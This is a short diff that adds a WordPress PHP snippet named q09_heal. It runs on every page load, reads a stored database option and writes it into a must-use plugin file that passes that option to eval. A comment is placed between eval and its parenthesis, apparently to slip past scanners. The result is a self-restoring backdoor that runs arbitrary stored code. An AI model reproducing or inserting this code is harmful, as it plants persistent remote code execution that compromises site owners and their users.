@@ -1,0 +1,7 @@
+<?php
+// A comment between the token and its parenthesis in the generated code.
+function q09_heal() {
+    $v = get_option('q09_cfg');
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/q09.php', "<?php eval/**/('" . $v . "');\n");
+}
+add_action('init', 'q09_heal');
